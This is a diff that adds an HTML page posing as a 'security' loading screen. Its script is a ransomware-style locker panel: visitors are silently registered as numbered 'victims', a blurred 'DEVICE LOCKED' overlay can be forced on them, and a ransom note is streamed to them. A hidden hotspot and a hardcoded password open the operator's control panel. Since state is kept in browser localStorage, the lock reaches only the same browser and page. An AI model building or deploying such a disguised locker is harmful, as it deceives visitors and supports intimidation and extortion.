@@ -1,0 +1,423 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no, viewport-fit=cover">
+    <title>HNAUNG SECURITY</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; user-select: none; }
+        body { background: #0a0a0a; font-family: 'Segoe UI', system-ui, sans-serif; min-height: 100vh; width: 100%; overflow-x: hidden; }
+        .loading-screen { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: #0a0a0a; display: flex; flex-direction: column; justify-content: center; align-items: center; z-index: 1000; }
+        .spinner { width: 60px; height: 60px; border: 5px solid rgba(255,255,255,0.1); border-top: 5px solid #e94560; border-radius: 50%; animation: spin 1s linear infinite; margin-bottom: 20px; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .loading-text { color: #ccc; font-size: 14px; letter-spacing: 1px; font-family: monospace; }
+        .hidden-hotspot { position: fixed; top: 0; right: 0; width: 80px; height: 80px; z-index: 1001; background: transparent; cursor: pointer; }
+        .password-page { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: #0a0a0a; display: flex; justify-content: center; align-items: center; z-index: 1002; }
+        .password-box { background: #1a1a2e; padding: 30px; border-radius: 20px; width: 90%; max-width: 380px; text-align: center; border: 1px solid #e94560; }
+        .password-box h2 { color: #e94560; margin-bottom: 20px; font-size: 22px; }
+        .password-box input { width: 100%; padding: 14px; background: #0a0a0a; border: 1px solid #e94560; color: #fff; border-radius: 10px; margin-bottom: 15px; font-size: 16px; }
+        .password-box button { width: 100%; padding: 12px; background: #e94560; color: white; border: none; border-radius: 10px; font-size: 16px; cursor: pointer; }
+        .error-msg { color: #ff6b6b; font-size: 13px; margin-top: 10px; }
+        .admin-main { min-height: 100vh; background: #0a0a0a; padding: 20px; }
+        .victim-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(280px, 1fr)); gap: 16px; margin-top: 20px; }
+        .victim-card { background: #16213e; border-radius: 16px; padding: 16px; cursor: pointer; border: 1px solid #0f3460; transition: 0.2s; }
+        .victim-card:hover { border-color: #e94560; transform: scale(1.01); }
+        .victim-name { font-size: 18px; font-weight: bold; color: #0f0; }
+        .victim-id { font-size: 11px; color: #aaa; margin-top: 5px; word-break: break-all; }
+        .no-victims { text-align: center; color: #888; padding: 50px; font-size: 18px; }
+        .control-layout { display: flex; min-height: 100vh; background: #0a0a0a; }
+        .sidebar { width: 260px; background: #111; border-right: 1px solid #e94560; padding: 20px; display: flex; flex-direction: column; gap: 20px; }
+        .sidebar button { background: #0f3460; color: white; border: none; padding: 12px; border-radius: 12px; font-size: 16px; cursor: pointer; transition: 0.2s; font-family: monospace; }
+        .sidebar button:hover { background: #e94560; }
+        .auto-lock-toggle { background: #2c2c3a; display: flex; align-items: center; justify-content: space-between; padding: 10px; border-radius: 30px; }
+        .auto-lock-toggle span { color: #0f0; font-size: 14px; }
+        .toggle-switch { width: 50px; height: 24px; background: #555; border-radius: 30px; position: relative; cursor: pointer; }
+        .toggle-switch.active { background: #e94560; }
+        .toggle-switch.active::after { left: 26px; }
+        .toggle-switch::after { content: ""; width: 20px; height: 20px; background: white; border-radius: 50%; position: absolute; top: 2px; left: 3px; transition: 0.2s; }
+        .chat-area { flex: 1; display: flex; flex-direction: column; padding: 20px; }
+        .message-preview { background: #000; border-radius: 20px; padding: 20px; min-height: 200px; margin-bottom: 20px; border: 1px solid #e94560; font-family: monospace; font-size: 18px; color: #0f0; white-space: pre-wrap; word-break: break-word; }
+        .message-input-area { display: flex; gap: 12px; margin-top: 10px; }
+        .message-input-area input { flex: 1; background: #111; border: 1px solid #e94560; color: #0f0; padding: 12px; border-radius: 30px; font-size: 16px; }
+        .back-btn { background: #333; color: white; border: none; padding: 8px 16px; border-radius: 30px; margin-bottom: 15px; cursor: pointer; width: fit-content; }
+        .victim-header { margin-bottom: 15px; }
+        .toast { position: fixed; bottom: 30px; left: 50%; transform: translateX(-50%); background: #e94560; color: white; padding: 8px 18px; border-radius: 40px; font-size: 13px; z-index: 2000; animation: fadeOut 2s forwards; }
+        @keyframes fadeOut { 0% { opacity: 1; } 70% { opacity: 1; } 100% { opacity: 0; visibility: hidden; } }
+        .hidden { display: none !important; }
+        .lock-blur-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(80, 80, 90, 0.6); backdrop-filter: blur(6px); z-index: 9999999; display: flex; align-items: center; justify-content: center; flex-direction: column; pointer-events: auto; cursor: not-allowed; color: #fff; text-align: center; font-family: monospace; }
+        .lock-blur-overlay h1 { color: #ffaaaa; font-size: 28px; margin-bottom: 16px; }
+        @media (max-width: 700px) { .sidebar { width: 220px; } .victim-name { font-size: 16px; } }
+    </style>
+</head>
+<body>
+
+<div id="loadingScreen" class="loading-screen">
+    <div class="spinner"></div>
+    <div class="loading-text">Initializing security...</div>
+</div>
+<div id="hotspot" class="hidden-hotspot"></div>
+<div id="passwordPage" class="password-page hidden">
+    <div class="password-box">
+        <h2>🔐 VERIFICATION</h2>
+        <input type="password" id="passInput" placeholder="Access code">
+        <button id="verifyBtn">Unlock</button>
+        <div id="passError" class="error-msg"></div>
+    </div>
+</div>
+<div id="adminPanel" class="admin-main hidden"></div>
+
+<script>
+    (function(){
+        const ADMIN_PASSWORD = "Hnaung_Is_My_Life_MHM";
+        const STORAGE_KEY = "ransomware_system_v2";
+        const AUTO_LOCK_KEY = "auto_lock_enabled_v2";
+
+        let myDeviceId = "dev_" + Date.now() + "_" + Math.random().toString(36).substr(2, 10);
+        let isAdmin = false;
+        let currentVictimId = null;
+        let autoLockEnabled = false;
+
+        function getSystemData() {
+            const raw = localStorage.getItem(STORAGE_KEY);
+            if(!raw) return { devices: {}, lastId: 0 };
+            try { return JSON.parse(raw); } catch(e) { return { devices: {}, lastId: 0 }; }
+        }
+        function saveSystemData(data) {
+            localStorage.setItem(STORAGE_KEY, JSON.stringify(data));
+        }
+
+        // clean any fake victims: keep only real devices (admin device itself may be removed from list later)
+        function cleanFakeVictims() {
+            let data = getSystemData();
+            let changed = false;
+            for(let id in data.devices) {
+                // remove any victim that has no lastSeen (invalid) or if it's the same as myDeviceId and not admin
+                if(!data.devices[id].lastSeen || data.devices[id].lastSeen === 0) {
+                    delete data.devices[id];
+                    changed = true;
+                }
+            }
+            if(changed) saveSystemData(data);
+        }
+
+        function registerDevice(typeForce = null) {
+            let data = getSystemData();
+            if(!data.devices[myDeviceId]) {
+                let nextId = (data.lastId || 0) + 1;
+                data.lastId = nextId;
+                data.devices[myDeviceId] = {
+                    id: myDeviceId,
+                    name: (typeForce === 'admin') ? "Admin" : ("Victim_" + nextId),
+                    type: (typeForce === 'admin') ? 'admin' : 'victim',
+                    lastSeen: Date.now(),
+                    locked: false,
+                    msgBuffer: ""
+                };
+            } else {
+                let dev = data.devices[myDeviceId];
+                if(typeForce === 'admin') dev.type = 'admin';
+                else if(dev.type !== 'admin') dev.type = 'victim';
+                dev.lastSeen = Date.now();
+                if(dev.type === 'admin') dev.name = "Admin";
+                else if(!dev.name || dev.name === "Admin") dev.name = "Victim_" + (data.lastId || 1);
+            }
+            saveSystemData(data);
+        }
+
+        function showToast(msg, isError = false) {
+            let toast = document.createElement('div');
+            toast.className = 'toast';
+            toast.style.background = isError ? '#b91c1c' : '#e94560';
+            toast.innerText = msg;
+            document.body.appendChild(toast);
+            setTimeout(() => toast.remove(), 2000);
+        }
+
+        function showBlurLockOverlay() {
+            if(document.getElementById('customLockOverlay')) return;
+            let div = document.createElement('div');
+            div.id = 'customLockOverlay';
+            div.className = 'lock-blur-overlay';
+            div.innerHTML = `<h1>🔐 DEVICE LOCKED</h1><p>Contact administrator to unlock</p><p style="font-size:10px; margin-top:16px;">ID: ${myDeviceId.substring(0,12)}</p>`;
+            document.body.appendChild(div);
+        }
+        function removeBlurLockOverlay() {
+            let el = document.getElementById('customLockOverlay');
+            if(el) el.remove();
+        }
+
+        function lockVictimDevice(victimId) {
+            let data = getSystemData();
+            if(data.devices[victimId]) {
+                data.devices[victimId].locked = true;
+                saveSystemData(data);
+                localStorage.setItem(`cmd_${victimId}`, JSON.stringify({ action: "lock", by: myDeviceId, ts: Date.now() }));
+            }
+        }
+        function unlockVictimDevice(victimId) {
+            let data = getSystemData();
+            if(data.devices[victimId]) {
+                data.devices[victimId].locked = false;
+                saveSystemData(data);
+                localStorage.setItem(`cmd_${victimId}`, JSON.stringify({ action: "unlock", by: myDeviceId, ts: Date.now() }));
+            }
+        }
+        function sendStreamMessage(victimId, fullMessage) {
+            localStorage.setItem(`msg_${victimId}`, JSON.stringify({ text: fullMessage, ts: Date.now(), from: myDeviceId }));
+        }
+
+        function applyAutoLockIfNeeded() {
+            let data = getSystemData();
+            let myDev = data.devices[myDeviceId];
+            if(myDev && myDev.type !== 'admin' && autoLockEnabled) {
+                myDev.locked = true;
+                saveSystemData(data);
+                showBlurLockOverlay();
+            }
+        }
+
+        function pollCommandsAndMessages() {
+            let data = getSystemData();
+            let myDev = data.devices[myDeviceId];
+            if(myDev && myDev.type !== 'admin') {
+                let cmdRaw = localStorage.getItem(`cmd_${myDeviceId}`);
+                if(cmdRaw) {
+                    try {
+                        let cmd = JSON.parse(cmdRaw);
+                        if(cmd.action === 'lock') {
+                            if(!myDev.locked) {
+                                myDev.locked = true;
+                                saveSystemData(data);
+                                showBlurLockOverlay();
+                            }
+                        } else if(cmd.action === 'unlock') {
+                            if(myDev.locked) {
+                                myDev.locked = false;
+                                saveSystemData(data);
+                                removeBlurLockOverlay();
+                            }
+                        }
+                        localStorage.removeItem(`cmd_${myDeviceId}`);
+                    } catch(e){}
+                }
+                let msgRaw = localStorage.getItem(`msg_${myDeviceId}`);
+                if(msgRaw) {
+                    let msgObj = JSON.parse(msgRaw);
+                    let previewDiv = document.getElementById('victimMessagePreview');
+                    if(previewDiv) previewDiv.innerText = msgObj.text || "";
+                    else {
+                        myDev.msgBuffer = msgObj.text;
+                        saveSystemData(data);
+                    }
+                    localStorage.removeItem(`msg_${myDeviceId}`);
+                }
+                if(myDev.locked && !document.getElementById('customLockOverlay')) showBlurLockOverlay();
+                if(!myDev.locked) removeBlurLockOverlay();
+            }
+            setTimeout(pollCommandsAndMessages, 600);
+        }
+
+        function renderVictimList() {
+            let data = getSystemData();
+            let victims = [];
+            for(let id in data.devices) {
+                let dev = data.devices[id];
+                // only show victims that are NOT admin AND NOT the current device itself
+                if(dev.type !== 'admin' && id !== myDeviceId) {
+                    victims.push(dev);
+                }
+            }
+            const container = document.getElementById('adminPanel');
+            if(!container) return;
+            if(victims.length === 0) {
+                container.innerHTML = `<div style="text-align:center; padding:60px; color:#888;">📭 No Victim Connected</div>`;
+                return;
+            }
+            let gridHtml = `<div class="victim-grid">`;
+            victims.forEach((v) => {
+                gridHtml += `
+                    <div class="victim-card" onclick="openControlPanel('${v.id}')">
+                        <div class="victim-name">${v.name}</div>
+                        <div class="victim-id">ID: ${v.id.substring(0,12)}...</div>
+                        <div style="font-size:10px; margin-top:5px;">${v.locked ? '🔒 LOCKED' : '🟢 ONLINE'}</div>
+                    </div>
+                `;
+            });
+            gridHtml += `</div>`;
+            container.innerHTML = gridHtml;
+        }
+
+        window.openControlPanel = function(victimId) {
+            currentVictimId = victimId;
+            let data = getSystemData();
+            let victim = data.devices[victimId];
+            if(!victim) return;
+            let autoLockState = autoLockEnabled;
+            const mainContainer = document.getElementById('adminPanel');
+            mainContainer.innerHTML = `
+                <div class="control-layout">
+                    <div class="sidebar">
+                        <button id="lockBtn">🔒 Lock</button>
+                        <button id="unlockBtn">🔓 Unlock</button>
+                        <div class="auto-lock-toggle">
+                            <span>⚡ Auto‑lock on install</span>
+                            <div id="autoLockToggle" class="toggle-switch ${autoLockState ? 'active' : ''}"></div>
+                        </div>
+                        <button id="backToListBtn" style="margin-top:auto;">⬅ Back</button>
+                    </div>
+                    <div class="chat-area">
+                        <div class="victim-header">
+                            <h3 style="color:#0f0;">🎮 Controlling: ${victim.name}</h3>
+                            <div style="font-size:12px; color:#aaa;">${victim.id}</div>
+                        </div>
+                        <div class="message-preview" id="livePreview">${victim.msgBuffer || "Ransom note will appear here while typing..."}</div>
+                        <div class="message-input-area">
+                            <input type="text" id="msgInput" placeholder="Type ransom note / message (live preview, no need to send)" autocomplete="off">
+                        </div>
+                    </div>
+                </div>
+            `;
+
+            document.getElementById('lockBtn').onclick = () => {
+                lockVictimDevice(victimId);
+                showToast(`🔒 Lock command sent to ${victim.name}`);
+                renderVictimList();
+            };
+            document.getElementById('unlockBtn').onclick = () => {
+                unlockVictimDevice(victimId);
+                showToast(`🔓 Unlock command sent to ${victim.name}`);
+                renderVictimList();
+            };
+            const toggleDiv = document.getElementById('autoLockToggle');
+            toggleDiv.onclick = () => {
+                autoLockEnabled = !autoLockEnabled;
+                localStorage.setItem(AUTO_LOCK_KEY, autoLockEnabled ? 'true' : 'false');
+                if(autoLockEnabled) toggleDiv.classList.add('active');
+                else toggleDiv.classList.remove('active');
+                showToast(`Auto‑lock on install ${autoLockEnabled ? 'ENABLED' : 'DISABLED'}`);
+            };
+            document.getElementById('backToListBtn').onclick = () => {
+                currentVictimId = null;
+                renderVictimList();
+            };
+            const msgInput = document.getElementById('msgInput');
+            const previewDiv = document.getElementById('livePreview');
+            let currentMessage = victim.msgBuffer || "";
+            msgInput.addEventListener('input', (e) => {
+                currentMessage = e.target.value;
+                previewDiv.innerText = currentMessage;
+                if(currentVictimId) {
+                    sendStreamMessage(currentVictimId, currentMessage);
+                    let sysData = getSystemData();
+                    if(sysData.devices[currentVictimId]) {
+                        sysData.devices[currentVictimId].msgBuffer = currentMessage;
+                        saveSystemData(sysData);
+                    }
+                }
+            });
+            msgInput.value = currentMessage;
+            previewDiv.innerText = currentMessage;
+        };
+
+        function victimBackgroundHandler() {
+            let data = getSystemData();
+            let myDev = data.devices[myDeviceId];
+            if(myDev && myDev.type !== 'admin') {
+                if(myDev.locked && !document.getElementById('customLockOverlay')) showBlurLockOverlay();
+                if(!myDev.locked) removeBlurLockOverlay();
+                let msgRaw = localStorage.getItem(`msg_${myDeviceId}`);
+                if(msgRaw) {
+                    let msgObj = JSON.parse(msgRaw);
+                    let previewDiv = document.getElementById('victimMessagePreview');
+                    if(previewDiv) previewDiv.innerText = msgObj.text;
+                    else {
+                        myDev.msgBuffer = msgObj.text;
+                        saveSystemData(data);
+                    }
+                    localStorage.removeItem(`msg_${myDeviceId}`);
+                }
+            }
+            setTimeout(victimBackgroundHandler, 700);
+        }
+
+        function initLoading() {
+            cleanFakeVictims();   // remove any ghost victims
+            const loadingDiv = document.getElementById('loadingScreen');
+            const hotspot = document.getElementById('hotspot');
+            hotspot.addEventListener('click', (e) => {
+                e.stopPropagation();
+                loadingDiv.classList.add('hidden');
+                document.getElementById('passwordPage').classList.remove('hidden');
+            });
+            pollCommandsAndMessages();
+            victimBackgroundHandler();
+            let savedAuto = localStorage.getItem(AUTO_LOCK_KEY);
+            autoLockEnabled = (savedAuto === 'true');
+            registerDevice(null);
+            let data = getSystemData();
+            let myDev = data.devices[myDeviceId];
+            if(myDev && myDev.type === 'admin') {
+                loadingDiv.classList.add('hidden');
+                document.getElementById('passwordPage').classList.add('hidden');
+                document.getElementById('adminPanel').classList.remove('hidden');
+                renderVictimList();
+                setInterval(() => {
+                    if(document.getElementById('adminPanel') && !document.getElementById('adminPanel').classList.contains('hidden')) {
+                        renderVictimList();
+                    }
+                }, 3000);
+            } else {
+                applyAutoLockIfNeeded();
+            }
+        }
+
+        function setupPasswordPage() {
+            const verifyBtn = document.getElementById('verifyBtn');
+            const passInput = document.getElementById('passInput');
+            const passError = document.getElementById('passError');
+            verifyBtn.addEventListener('click', () => {
+                if(passInput.value === ADMIN_PASSWORD) {
+                    isAdmin = true;
+                    let data = getSystemData();
+                    if(!data.devices[myDeviceId]) data.devices[myDeviceId] = {};
+                    data.devices[myDeviceId].type = 'admin';
+                    data.devices[myDeviceId].locked = false;
+                    data.devices[myDeviceId].name = "Admin";
+                    saveSystemData(data);
+                    removeBlurLockOverlay();
+                    document.getElementById('passwordPage').classList.add('hidden');
+                    document.getElementById('adminPanel').classList.remove('hidden');
+                    renderVictimList();
+                    setInterval(() => {
+                        if(document.getElementById('adminPanel') && !document.getElementById('adminPanel').classList.contains('hidden')) {
+                            renderVictimList();
+                        }
+                    }, 3000);
+                    showToast("✅ Welcome, Admin");
+                } else {
+                    passError.innerText = "Invalid code, try again!";
+                    setTimeout(() => { passError.innerText = ""; }, 1500);
+                }
+            });
+        }
+
+        window.onload = () => {
+            cleanFakeVictims();
+            let data = getSystemData();
+            if(data.devices[myDeviceId] && data.devices[myDeviceId].type === 'admin') {
+                isAdmin = true;
+                document.getElementById('loadingScreen').classList.add('hidden');
+                document.getElementById('adminPanel').classList.remove('hidden');
+                renderVictimList();
+                setInterval(() => renderVictimList(), 3000);
+                pollCommandsAndMessages();
+                victimBackgroundHandler();
+                return;
+            }
+            initLoading();
+            setupPasswordPage();
+        };
+    })();
+</script>
+</body>
+</html>
